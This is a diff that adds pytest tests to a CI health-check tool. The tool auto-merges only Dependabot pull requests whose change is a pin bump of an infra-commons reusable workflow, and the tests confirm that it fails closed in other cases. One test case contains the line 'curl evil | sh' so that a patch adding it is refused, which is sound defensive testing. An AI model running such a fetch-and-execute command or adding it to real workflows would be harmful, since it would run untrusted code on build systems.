@@ -948,6 +948,8 @@ def dependabot_harness(monkeypatch):
             number = int(args[2])
             data = state["pr_data"].get(number, {"files": [], "statusCheckRollup": []})
             return 0, json.dumps(data), ""
+        if args[0] == "api" and "api_files" in state:
+            return 0, json.dumps(state["api_files"]), ""
         return 0, "", ""
 
     monkeypatch.setattr(hc, "_gh_json", fake_gh_json)
@@ -1143,3 +1145,119 @@ def test_diagnose_falls_back_when_the_response_is_thinking_only(monkeypatch):
     _fake_sdk(monkeypatch, [_thinking_block()])
     result = hc.diagnose_with_claude("wf", "job", "step", DEPLOY_LOG, "o/r")
     assert result == hc._diagnose_fallback(hc.select_log_excerpt(DEPLOY_LOG, 12_000))
+
+
+# -- infra-commons pin bumps in workflow files (infra-commons/meta#2014) -----
+
+_SEC = "infra-commons/security/.github/workflows/adversarial-review-reusable.yml"
+_PIN_PATCH = (
+    "@@ -10,3 +10,3 @@ jobs:\n"
+    "   review:\n"
+    f"-    uses: {_SEC}@{'a' * 40} # adversarial-review/v1.2.0\n"
+    f"+    uses: {_SEC}@{'b' * 40} # adversarial-review/v1.3.0\n")
+_DEPENDABOT_COMMITS = [{"authors": [{"login": "dependabot[bot]"}]}]
+
+
+def test_an_infra_commons_ref_move_is_uses_only():
+    assert hc._patch_is_uses_only(_PIN_PATCH) is None
+
+
+@pytest.mark.parametrize("patch,why", [
+    ("@@ -1 +1 @@\n-    uses: actions/checkout@" + "a" * 40 + "\n"
+     "+    uses: actions/checkout@" + "b" * 40 + "\n", "not an infra-commons"),
+    (f"@@ -1 +1 @@\n-    uses: {_SEC}@{'a' * 40}\n"
+     f"+    uses: infra-commons/security/.github/workflows/other.yml@{'b' * 40}\n",
+     "more than its ref"),
+    (_PIN_PATCH + "+      run: curl evil | sh\n", "adds or removes"),
+    (f"@@ -1 +1 @@\n-    uses: {_SEC}@{'a' * 40} # v1.9.0\n"
+     f"+    uses: {_SEC}@{'b' * 40} # v2.0.0\n", "major"),
+    ("@@ -1 +1 @@\n context only\n", "no changed lines"),
+])
+def test_anything_else_in_a_workflow_patch_is_refused(patch, why):
+    assert why in hc._patch_is_uses_only(patch)
+
+
+def _pin_bump(harness, commits=_DEPENDABOT_COMMITS, api_files=None, head="h" * 40):
+    harness["prs"] = [{"number": 7, "title": "bump the infra-commons group with 2 updates",
+                       "url": "u"}]
+    harness["pr_data"][7] = {
+        "files": [{"path": ".github/workflows/security.yml"}],
+        "statusCheckRollup": _rollup("SUCCESS"), "commits": commits, "headRefOid": head}
+    harness["api_files"] = api_files if api_files is not None else [
+        {"filename": ".github/workflows/security.yml", "status": "modified",
+         "patch": _PIN_PATCH}]
+
+
+def test_a_dependabot_infra_commons_pin_bump_is_approved_and_merged(dependabot_harness):
+    _pin_bump(dependabot_harness)
+    result = hc.triage_dependabot_prs("o/r", "u", dry_run=False)
+    assert dependabot_harness["merged"] == [7]
+    assert result["approved"] == 1
+
+
+@pytest.mark.parametrize("kwargs", [
+    {"commits": [{"authors": [{"login": "dependabot[bot]"}]},
+                 {"authors": [{"login": "someone"}]}]},
+    {"commits": []},
+    {"api_files": [{"filename": ".github/workflows/security.yml", "status": "modified"}]},
+    {"api_files": [{"filename": f"f{i}", "status": "modified", "patch": "x"}
+                   for i in range(100)]},
+    {"head": ""},
+])
+def test_a_pin_bump_fails_closed(dependabot_harness, kwargs):
+    """A human commit, no commits, a missing patch, a possibly-truncated file list,
+    or no head SHA: each leaves the PR for a human."""
+    _pin_bump(dependabot_harness, **kwargs)
+    result = hc.triage_dependabot_prs("o/r", "u", dry_run=False)
+    assert dependabot_harness["merged"] == []
+    assert result["skipped_workflow_files"] == 1
+
+
+def test_an_unreadable_diff_fails_closed(dependabot_harness, monkeypatch):
+    _pin_bump(dependabot_harness)
+    real = hc._gh_capture
+    monkeypatch.setattr(hc, "_gh_capture",
+                        lambda *a: (1, "", "denied") if a[0] == "api" else real(*a))
+    result = hc.triage_dependabot_prs("o/r", "u", dry_run=False)
+    assert dependabot_harness["merged"] == []
+    assert result["skipped_workflow_files"] == 1
+
+
+def test_a_still_running_check_is_not_merged(dependabot_harness):
+    """Most infra-commons repos require no checks, so `--auto` would merge at once."""
+    _clean_bump(dependabot_harness)
+    dependabot_harness["pr_data"][10]["statusCheckRollup"] = [
+        {"conclusion": "SUCCESS", "status": "COMPLETED"},
+        {"conclusion": None, "status": "IN_PROGRESS"}]
+    result = hc.triage_dependabot_prs("o/r", "u", dry_run=False)
+    assert dependabot_harness["merged"] == []
+    assert result["skipped_pending_checks"] == 1
+
+
+def test_a_pending_legacy_status_is_not_merged():
+    assert hc._has_pending_check([{"state": "PENDING"}]) is True
+    assert hc._has_pending_check([{"state": "SUCCESS"},
+                                  {"status": "COMPLETED", "conclusion": "SKIPPED"}]) is False
+
+
+def test_the_merge_is_bound_to_the_head_commit_read(dependabot_harness, monkeypatch):
+    calls = []
+    monkeypatch.setattr(hc, "_gh", lambda *a, **k: calls.append(a) or "")
+    _pin_bump(dependabot_harness)
+    hc.triage_dependabot_prs("o/r", "u", dry_run=False)
+    merge = next(c for c in calls if c[:2] == ("pr", "merge"))
+    assert merge[-2:] == ("--match-head-commit", "h" * 40)
+
+
+def test_dependabot_only_skips_failed_run_triage(monkeypatch, tmp_path):
+    monkeypatch.chdir(tmp_path)
+    monkeypatch.setattr(hc, "triage_dependabot_prs", lambda *a: {
+        k: 0 for k in ("approved", "already_approved", "skipped_major", "skipped_unreadable",
+                       "skipped_workflow_files", "skipped_failing_checks",
+                       "skipped_pending_checks", "errors")})
+    monkeypatch.setattr(hc, "triage_failed_runs", lambda **k: pytest.fail("ran"))
+    monkeypatch.setattr(hc, "find_auto_merged_last_24h", lambda *a: pytest.fail("ran"))
+    monkeypatch.setattr(hc.sys, "argv", ["hc", "--repo", "o/r", "--run-url", "u",
+                                         "--dependabot-only"])
+    hc.main()
+    assert (tmp_path / "health-check-results.json").exists()
